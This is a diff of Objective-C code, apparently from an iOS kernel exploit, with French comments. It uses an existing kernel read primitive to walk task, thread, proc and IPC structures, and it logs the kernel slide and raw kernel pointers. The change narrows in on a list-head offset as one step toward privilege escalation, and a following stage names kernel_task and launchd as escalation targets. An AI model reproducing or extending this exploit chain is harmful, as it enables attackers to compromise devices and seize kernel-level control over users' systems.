@@ -1660,26 +1660,22 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v157: B1b -- MESURE PURE: l'offset du maillon de liste des threads.
+    // v158: B1b -- MESURE PURE: la nature de l'element a task+0x760.
     //
-    // Le scan v152 de task+0x6c0..0x850 est COMPLET (runlog_v152a) : la coupure
-    // de l'appareil est venue APRES, sur la lecture a premier+0x450, c'est-a-dire
-    // sur le saut qu'on s'interdit desormais.  Aucun des 50 mots n'a ete perdu.
+    // Mesure v157 (runlog_v157a) : sur NOTRE tache,
+    //     task+0x760 : next = 0xffffffe0a98c8750, prev = 0xffffffe0a8617748
+    // et *(next + 8) = 0x1bc148690, qui n'est pas un pointeur.  Donc la tete ne
+    // pointe PAS vers un maillon place au debut de l'element : soit l'element
+    // n'est pas un thread, soit son maillon est a un autre offset.
     //
-    // Parmi les tetes candidates de cette tranche, une seule a ses DEUX elements
-    // dans la region des threads (0xffffffde1d...) :
-    //     task+0x760 : next = 0xffffffde1d45cf20, prev = 0xffffffde1d14c868
-    // Les autres ont leurs elements dans la region des procs (0xffffffdf00b3...)
-    // ou des thread_ro (0xffffffdd36...), donc ce ne sont pas des listes de
-    // threads.  task+0x6d0 est d'ailleurs une tete valide (invariant verifie
-    // avant la coupure) mais ses elements sont des objets de proc.
+    // On dumpe l'element sur une plage BORNNEE ([E, E+0x100]) et on signale :
+    //   - toute valeur egale a la tete (le maillon est a cet offset) ;
+    //   - toute valeur egale a notre thread, notre tache, notre proc ;
+    //   - toute valeur egale a l'autre extremite (prev de la tete).
+    // Aucune adresse n'est calculee a partir d'un offset de structure : toutes
+    // les lectures sont dans la plage bornee de l'element.
     //
-    // On mesure l'offset du maillon SANS AUCUN SAUT : on marche la liste depuis
-    // la tete, et on cherche l'element qui tombe dans
-    // [notreThread, notreThread + 0x1000].  C'est le maillon de NOTRE thread, et
-    //     thread_task_threads = element - notreThread
-    // Toutes les lectures sont a la tete ou a un element de la liste : aucune
-    // adresse n'est calculee a partir d'un offset de structure.
+    // KRW_HEAD_OFFSET permet de tester une autre tete sans rebuild.
     //
     // Aucune ecriture noyau.
     BOOL escalated = NO;
@@ -1694,10 +1690,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const int B1B_BUDGET = 42;
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
-    const uint64_t kTaskThreads = 0x760;   // MESURE v152 : seule tete a elements
-                                            // dans la region des threads
+    const uint64_t kTaskThreads = 0x760;   // MESURE v152
 
-    // v157 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
+    // v158 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
         objectForKey:@"KRW_HEAD_OFFSET"];
@@ -1705,6 +1700,12 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                         (long)kTaskThreads;
     if (headOffset < 0) headOffset = 0;
     if (headOffset > 0x2000) headOffset = 0x2000;
+
+    NSString *chunkEnv2 = [NSProcessInfo.processInfo.environment
+        objectForKey:@"KRW_ELEM_CHUNK"];
+    long elemChunk = chunkEnv2.length ? strtol(chunkEnv2.UTF8String, NULL, 0) : 0;
+    if (elemChunk < 0) elemChunk = 0;
+    if (elemChunk > 1) elemChunk = 1;
 
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
@@ -1737,8 +1738,9 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v157 slide=%#llx selfpid=%d thread_name=%u head=%#lx",
-            slide, getpid(), (unsigned)selfThreadName, headOffset]];
+            @"B1b_SYNC v158 slide=%#llx selfpid=%d thread_name=%u head=%#lx "
+            @"elemChunk=%ld",
+            slide, getpid(), (unsigned)selfThreadName, headOffset, elemChunk]];
 
         // ===== S1: notre tache -> notre espace IPC -> notre port de thread =====
         uint64_t task = p + 0x768;
@@ -1814,7 +1816,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S2: la tete, et la verification de son invariant =====
+        // ===== S2: la tete, puis le dump borne de son premier element =====
         {
             uint64_t hd[2] = {0, 0};
             if (!safe(head) ||
@@ -1830,65 +1832,53 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 @"S2 head task+%#lx next=%#llx prev=%#llx canon=%d/%d ops=%d",
                 headOffset, first, last, safe(first) ? 1 : 0, safe(last) ? 1 : 0,
                 b1bOps]];
-            if (!safe(first) || !safe(first + 8)) {
+            if (!safe(first)) {
                 [self writeRunLog:@"S2 ABORT premier element non canonique"];
                 goto b1b_done;
             }
-            uint64_t firstPrev = 0;
-            if (krw_kreadbuf(first + 8, &firstPrev, sizeof(firstPrev)) !=
-                KRWStatusOK) {
-                [self writeRunLog:@"S2 ABORT prev du premier illisible"];
-                goto b1b_done;
-            }
-            b1bOps++;
-            BOOL inv = (dec39(firstPrev) == head);
+            uint64_t base = first + (uint64_t)elemChunk * 0x100;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S2 firstPrev=%#llx ==head=%d ops=%d",
-                dec39(firstPrev), inv ? 1 : 0, b1bOps]];
-            if (!inv) {
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S2_ABORT task+%#lx n est pas une tete de liste valide",
-                    headOffset]];
-                goto b1b_done;
-            }
-
-            // ===== S3: la marche, sans aucun saut =====
-            uint64_t cur = first;
-            int nStep = 0, nFound = 0;
-            for (int step = 0; step < 24 && b1bOps < B1B_BUDGET - 2; step++) {
-                if (!safe(cur) || cur == head) break;
-                uint64_t lk[2] = {0, 0};
-                if (krw_kreadbuf(cur, lk, sizeof(lk)) != KRWStatusOK) {
+                @"S2_DUMP elem=%#llx base=%#llx (elem+%#llx) ops=%d",
+                first, base, (uint64_t)elemChunk * 0x100, b1bOps]];
+            int nHeadRef = 0;
+            for (int r = 0; r < 16 && b1bOps < B1B_BUDGET - 2; r++) {
+                uint64_t addr = base + (uint64_t)r * 16;
+                if (!safe(addr)) continue;
+                uint64_t pair[2] = {0, 0};
+                if (krw_kreadbuf(addr, pair, sizeof(pair)) != KRWStatusOK) {
                     b1bOps++;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S3_WALK step=%d cur=%#llx ILLISIBLE ops=%d",
-                        step, cur, b1bOps]];
-                    break;
+                    continue;
                 }
                 b1bOps++;
-                nStep++;
-                uint64_t nx = dec39(lk[0]);
-                uint64_t pv = dec39(lk[1]);
-                BOOL isOurs = (cur >= thread && cur < thread + 0x1000);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_WALK step=%d cur=%#llx next=%#llx prev=%#llx "
-                    @"isOurs=%d offset=%#llx ops=%d",
-                    step, cur, nx, pv, isOurs ? 1 : 0,
-                    (unsigned long long)(isOurs ? cur - thread : 0), b1bOps]];
-                if (isOurs) {
-                    nFound++;
+                for (int k = 0; k < 2; k++) {
+                    uint64_t v = pair[k];
+                    uint64_t d = dec39(v);
+                    uint64_t off = (uint64_t)elemChunk * 0x100 +
+                                   (uint64_t)r * 16 + (uint64_t)k * 8;
+                    BOOL isHeadRef = (d == head);
+                    BOOL isLastRef = (d == last);
+                    BOOL isThreadRef = (d == thread);
+                    BOOL isTaskRef = (d == task);
+                    BOOL isProcRef = (d == p);
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S3_FOUND thread_task_threads=%#llx (maillon a "
-                        @"thread+%#llx)",
-                        (unsigned long long)(cur - thread),
-                        (unsigned long long)(cur - thread)]];
+                        @"S2_W elem+%#04llx raw=%#llx dec=%#llx canon=%d "
+                        @"isHead=%d isLast=%d isThread=%d isTask=%d isProc=%d",
+                        (unsigned long long)off, v, d, safe(d) ? 1 : 0,
+                        isHeadRef ? 1 : 0, isLastRef ? 1 : 0,
+                        isThreadRef ? 1 : 0, isTaskRef ? 1 : 0,
+                        isProcRef ? 1 : 0]];
+                    if (isHeadRef) {
+                        nHeadRef++;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S2_FOUND la tete est referencee a elem+%#llx "
+                            @"(maillon a cet offset)",
+                            (unsigned long long)off]];
+                    }
                 }
-                if (nx == head || nx == cur) break;
-                cur = nx;
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S3_RESULT head=%#lx nStep=%d nFound=%d ops=%d budget=%d",
-                headOffset, nStep, nFound, b1bOps, B1B_BUDGET]];
+                @"S2_RESULT elemChunk=%ld nHeadRef=%d ops=%d budget=%d",
+                elemChunk, nHeadRef, b1bOps, B1B_BUDGET]];
         }
 
     b1b_done:;
@@ -1896,7 +1886,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v157: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v158: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
